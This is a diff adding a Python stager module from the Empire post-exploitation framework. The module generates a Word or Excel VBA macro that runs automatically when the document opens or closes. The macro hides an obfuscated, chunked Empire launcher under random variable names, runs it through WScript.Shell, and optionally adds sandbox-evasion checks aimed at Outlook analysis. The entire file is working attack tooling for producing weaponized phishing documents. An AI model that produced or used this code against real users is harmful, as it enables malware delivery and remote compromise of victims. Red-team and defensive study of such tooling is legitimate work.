@@ -1,0 +1,209 @@
+import secrets
+import string
+
+from empire.server.common import helpers
+from empire.server.core.exceptions import StagerGenerationException
+
+
+class Stager:
+    def __init__(self, mainMenu):
+        self.info = {
+            "Name": "Macro",
+            "Authors": [
+                {
+                    "Name": "Will Schroeder",
+                    "Handle": "@harmj0y",
+                    "Link": "https://twitter.com/harmj0y",
+                },
+                {
+                    "Name": "",
+                    "Handle": "@enigma0x3",
+                    "Link": "",
+                },
+            ],
+            "Description": "Generates an office macro for Empire, compatible with office 97-2003, and 2007 file types.",
+            "Comments": [
+                "http://enigma0x3.wordpress.com/2014/01/11/using-a-powershell-payload-in-a-client-side-attack/"
+            ],
+        }
+
+        self.options = {
+            "Listener": {
+                "Description": "Listener to generate stager for.",
+                "Required": True,
+                "Value": "",
+            },
+            "Language": {
+                "Description": "Language of the stager to generate.",
+                "Required": True,
+                "Value": "powershell",
+                "SuggestedValues": ["powershell", "ironpython", "csharp"],
+                "Strict": True,
+            },
+            "OutFile": {
+                "Description": "Filename that should be used for the generated output, otherwise returned as a string.",
+                "Required": False,
+                "Value": "workbook.cls",
+            },
+            "Base64": {
+                "Description": "Base64 encode the output.",
+                "Required": True,
+                "Value": True,
+            },
+            "Obfuscate": {
+                "Description": "Obfuscate the launcher powershell code, uses the ObfuscateCommand for obfuscation types.",
+                "Required": False,
+                "Value": False,
+                "DependsOn": [{"name": "Language", "values": ["powershell"]}],
+            },
+            "ObfuscateCommand": {
+                "Description": "The Invoke-Obfuscation command to use.",
+                "Required": False,
+                "Value": r"Token\All\1",
+                "DependsOn": [
+                    {"name": "Language", "values": ["powershell"]},
+                    {"name": "Obfuscate", "values": ["True"]},
+                ],
+            },
+            "UserAgent": {
+                "Description": "User-agent string to use for the staging request (default, none, or other).",
+                "Required": False,
+                "Value": "default",
+            },
+            "Proxy": {
+                "Description": "Proxy to use for request (default, none, or other).",
+                "Required": False,
+                "Value": "default",
+            },
+            "ProxyCreds": {
+                "Description": r"Proxy credentials ([domain\]username:password) to use for request (default, none, or other).",
+                "Required": False,
+                "Value": "default",
+            },
+            "Bypasses": {
+                "Description": "Bypasses as a space separated list to be prepended to the launcher",
+                "Required": False,
+                "Value": "",
+                "BypassLanguage": "powershell",
+            },
+            "OutlookEvasion": {
+                "Description": "Include BC-Security's Outlook Sandbox evasion code",
+                "Required": False,
+                "Value": False,
+            },
+            "Trigger": {
+                "Description": "Trigger for the macro (autoopen, autoclose).",
+                "Required": True,
+                "Value": "autoopen",
+                "SuggestedValues": ["autoopen", "autoclose"],
+                "Strict": True,
+            },
+            "DocType": {
+                "Description": "Type of document to generate (word, excel).",
+                "Required": True,
+                "Value": "word",
+                "SuggestedValues": ["word", "excel"],
+                "Strict": True,
+            },
+        }
+
+        self.mainMenu = mainMenu
+
+    def generate(self):
+        # extract all of our options
+        language = self.options["Language"]["Value"]
+        listener_name = self.options["Listener"]["Value"]
+        base64 = self.options["Base64"]["Value"]
+        obfuscate = self.options["Obfuscate"]["Value"]
+        obfuscate_command = self.options["ObfuscateCommand"]["Value"]
+        user_agent = self.options["UserAgent"]["Value"]
+        proxy = self.options["Proxy"]["Value"]
+        proxy_creds = self.options["ProxyCreds"]["Value"]
+        bypasses = self.options["Bypasses"]["Value"]
+        outlook_evasion = self.options["OutlookEvasion"]["Value"]
+        trigger = self.options["Trigger"]["Value"]
+        doc_type = self.options["DocType"]["Value"]
+
+        if doc_type.lower() == "excel":
+            if trigger.lower() == "autoopen":
+                macro_sub_name = "Workbook_Open()"
+            else:
+                macro_sub_name = "Workbook_BeforeClose(Cancel As Boolean)"
+        elif trigger.lower() == "autoopen":
+            macro_sub_name = "AutoOpen()"
+        else:
+            macro_sub_name = "AutoClose()"
+
+        encode = base64
+        invoke_obfuscation = obfuscate
+        outlook_evasion_bool = outlook_evasion
+
+        if language in ["csharp", "ironpython"]:
+            launcher = self.mainMenu.stagergenv2.generate_exe_oneliner_routed(
+                language=language,
+                obfuscate=invoke_obfuscation,
+                obfuscation_command=obfuscate_command,
+                encode=encode,
+                listener_name=listener_name,
+                bypasses=bypasses,
+            )
+        elif language == "powershell":
+            launcher = self.mainMenu.stagergenv2.generate_launcher(
+                listener_name=listener_name,
+                language=language,
+                encode=encode,
+                obfuscate=invoke_obfuscation,
+                obfuscation_command=obfuscate_command,
+                user_agent=user_agent,
+                proxy=proxy,
+                proxy_creds=proxy_creds,
+                bypasses=bypasses,
+            )
+
+        if not launcher:
+            raise StagerGenerationException("Error in launcher command generation.")
+
+        set_string = "".join(
+            secrets.choice(string.ascii_letters)
+            for i in range(secrets.randbelow(len(listener_name)) + 1)
+        )
+        set_method = "".join(
+            secrets.choice(string.ascii_letters)
+            for i in range(secrets.randbelow(len(listener_name)) + 1)
+        )
+
+        chunks = list(helpers.chunks(launcher, 50))
+        payload = "\tDim " + set_string + " As String\n"
+        payload += "\t" + set_string + ' = "' + str(chunks[0]) + '"\n'
+        for chunk in chunks[1:]:
+            payload += (
+                "\t" + set_string + " = " + set_string + ' + "' + str(chunk) + '"\n'
+            )
+
+        macro = f"Sub {macro_sub_name}\n"
+        macro += "\t" + set_method + "\n"
+        macro += "End Sub\n\n"
+
+        macro += "Public Function " + set_method + "() As Variant\n"
+
+        if outlook_evasion_bool is True:
+            macro += '\tstrComputer = "."\n'
+            macro += '\tSet objWMIService = GetObject("winmgmts:\\\\" & strComputer & "\\root\\cimv2")\n'
+            macro += '\tSet ID = objWMIService.ExecQuery("Select IdentifyingNumber from Win32_ComputerSystemproduct")\n'
+            macro += "\tFor Each objItem In ID\n"
+            macro += (
+                '\t\tIf StrComp(objItem.IdentifyingNumber, "2UA20511KN") = 0 Then End\n'
+            )
+            macro += "\tNext\n"
+            macro += '\tSet disksize = objWMIService.ExecQuery("Select Size from Win32_logicaldisk")\n'
+            macro += "\tFor Each objItem In disksize\n"
+            macro += "\t\tIf (objItem.Size = 42949603328#) Then End\n"
+            macro += "\t\tIf (objItem.Size = 68719443968#) Then End\n"
+            macro += "\tNext\n"
+
+        macro += payload
+        macro += '\tSet asd = CreateObject("WScript.Shell")\n'
+        macro += "\tasd.Run(" + set_string + ")\n"
+        macro += "End Function\n"
+
+        return macro
